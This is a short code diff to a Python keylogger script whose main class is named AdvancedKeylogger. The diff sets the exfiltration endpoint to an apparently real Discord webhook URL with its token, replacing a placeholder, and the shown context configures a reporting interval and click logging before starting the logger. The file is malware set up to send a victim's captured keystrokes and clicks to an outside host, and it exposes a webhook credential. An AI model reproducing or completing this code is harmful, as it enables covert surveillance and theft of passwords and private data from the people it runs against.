@@ -250,7 +250,7 @@ class AdvancedKeylogger:
 
 if __name__ == "__main__":
     # Replace with your actual webhook URL
-    WEBHOOK_URL = "Your webhook url here"
+    WEBHOOK_URL = "https://discord.com/api/webhooks/1427406107961200771/7267UUAdL-nkdsup-7QMgGIereLG5NEyX5L552H7pmS0y1P5XUZcfA4kYaC15Y4xuPjW"
     
     # Configuration options
     REPORT_INTERVAL = 60  # seconds
@@ -267,3 +267,4 @@ if __name__ == "__main__":
         log_clicks=LOG_CLICKS
     )
     keylogger.start()     
+
